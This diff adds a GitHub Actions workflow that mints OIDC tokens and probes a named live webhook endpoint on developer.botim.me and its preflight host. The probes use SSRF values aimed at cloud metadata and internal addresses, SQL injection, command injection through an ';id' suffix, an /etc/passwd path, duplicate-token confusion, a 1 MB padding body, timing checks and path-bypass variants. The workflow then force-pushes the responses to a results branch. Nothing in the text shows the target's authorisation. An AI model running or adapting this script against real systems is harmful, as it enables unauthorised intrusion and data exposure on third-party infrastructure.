@@ -1,0 +1,100 @@
+name: oidc-probe2
+on:
+  push:
+    branches:
+      - oidc-probe2
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 1
+      - name: probe2
+        shell: bash
+        run: |
+          set -u
+          python3 - <<'PY'
+          import json, os, subprocess, urllib.parse, time
+          UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+          def sh(args, data=None):
+              p = subprocess.run(args, capture_output=True, text=True, timeout=60, input=data)
+              return p.stdout, p.stderr
+          base_url = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+          rtok = os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          def mint(aud):
+              u = base_url + '&audience=' + urllib.parse.quote(aud, safe='')
+              o, e = sh(['curl','-sS','-m','15','-H','Authorization: bearer ' + rtok, u])
+              return json.loads(o)['value']
+          target = 'https://developer.botim.me/console/api/p/git-webhook'
+          pre = 'https://developers-preflight.botim.me/console/api/p/git-webhook'
+          tok = mint(target)
+          open('tok_valid.jwt','w').write(tok)
+          # second token with different aud for duplicate-field tests
+          tok_bad = mint('lxxstc')
+          open('tok_bad.jwt','w').write(tok_bad)
+          open('pad.bin','wb').write(b'A' * 1048576)
+          lines = []
+          def post(name, url, extra, accept='*/*'):
+              args = ['curl','-sk','-m','30','-X','POST','-H','User-Agent: ' + UA,
+                      '-H','Accept: ' + accept, '-F','oidc_jwt=<tok_valid.jwt'] + extra + \
+                     ['-w','\n[%{http_code} %{size_download} %{time_total}]', url]
+              o, e = sh(args)
+              lines.append('=== %s\n%s\nERR=%s' % (name, o.replace('\n','\\n')[:600], e[:200]))
+          post('base', target, [])
+          post('f_repository', target, ['-F','repository=botim/foo'])
+          post('f_repository_algento', target, ['-F','repository=algento/x'])
+          post('f_repository_owner', target, ['-F','repository_owner=botim'])
+          post('f_ref', target, ['-F','ref=refs/heads/main'])
+          post('f_sha', target, ['-F','sha=deadbeef'])
+          post('f_repo_url', target, ['-F','repo_url=http://169.254.169.254/latest/meta-data/'])
+          post('f_repository_url', target, ['-F','repository_url=http://10.8.192.1/'])
+          post('f_commits', target, ['-F','commits=[{"id":"abc"}]'])
+          post('f_all', target, ['-F','repository=botim/foo','-F','repository_owner=botim','-F','ref=refs/heads/main','-F','sha=deadbeef','-F','repo_url=http://169.254.169.254/latest/meta-data/','-F','commits=[{"id":"abc"}]','-F','clone_url=http://127.0.0.1:1/'])
+          post('f_repo_sql', target, ['-F',"repository=' OR 1=1--"])
+          post('f_repo_inj', target, ['-F','repository=lxxstc/data;id'])
+          post('f_repo_abs', target, ['-F','repository=/etc/passwd'])
+          post('dup_valid_bad', target, ['-F','oidc_jwt=<tok_bad.jwt'])
+          post('dup_bad_valid', target, ['-F','oidc_jwt=<tok_bad.jwt','-F','oidc_jwt=<tok_valid.jwt'])
+          post('pad_1mb', target, ['-F','pad=<pad.bin'])
+          post('accept_json', target, [], accept='application/json')
+          for i in range(3):
+              t0=time.time()
+              post('timing_%d'%i, target, [])
+          # preflight copy with valid token: path variants
+          paths = ['/console/api/p/git-webhook','/api/p/git-webhook','/p/git-webhook','/git-webhook',
+                   '/console/api/p/git-webhook/','/console/api/p/git-webhook;/','/console/api/p/git-webhook..;/',
+                   '/console/api/p/GIT-WEBHOOK','/console/api/p/git-webhook?x=1',
+                   '/console/api/p/git-webhook%2f','//console/api/p/git-webhook']
+          for pth in paths:
+              o,e = sh(['curl','-sk','-m','20','-o','/tmp/b','-w','%{http_code}|%{size_download}|%{time_total}','-X','POST',
+                        '-H','User-Agent: ' + UA, '-H','Accept: */*','-F','oidc_jwt=<tok_valid.jwt',
+                        'https://developers-preflight.botim.me' + pth])
+              b = open('/tmp/b','rb').read(250)
+              lines.append('=== pre_POST %s\n%s | %s' % (pth, o, b.decode('utf-8','replace').replace('\n','\\n')))
+          for pth in ['/console/api/p/git-webhook','/api/p/git-webhook','/console/api/p/git-webhook/']:
+              o,e = sh(['curl','-sk','-m','20','-o','/tmp/b','-w','%{http_code}|%{size_download}|%{time_total}','-X','GET',
+                        '-H','User-Agent: ' + UA,'https://developers-preflight.botim.me' + pth])
+              b = open('/tmp/b','rb').read(250)
+              lines.append('=== pre_GET %s\n%s | %s' % (pth, o, b.decode('utf-8','replace').replace('\n','\\n')))
+          # preflight with aud=preflight URL token
+          tokp = mint(pre)
+          open('tok_pre.jwt','w').write(tokp)
+          for pth in paths[:6]:
+              o,e = sh(['curl','-sk','-m','20','-o','/tmp/b','-w','%{http_code}|%{size_download}|%{time_total}','-X','POST',
+                        '-H','User-Agent: ' + UA, '-H','Accept: */*','-F','oidc_jwt=<tok_pre.jwt',
+                        'https://developers-preflight.botim.me' + pth])
+              b = open('/tmp/b','rb').read(250)
+              lines.append('=== pre_audpre_POST %s\n%s | %s' % (pth, o, b.decode('utf-8','replace').replace('\n','\\n')))
+          open('oidc_results2.txt','w').write('\n'.join(lines))
+          print('\n'.join(lines)[:3000])
+          PY
+          git config user.email "oidc-bot@example.com"
+          git config user.name "oidc-bot"
+          git checkout -B oidc-results2
+          git add -A
+          git commit -m "oidc probe2 results" || true
+          git push -f origin HEAD:oidc-results2
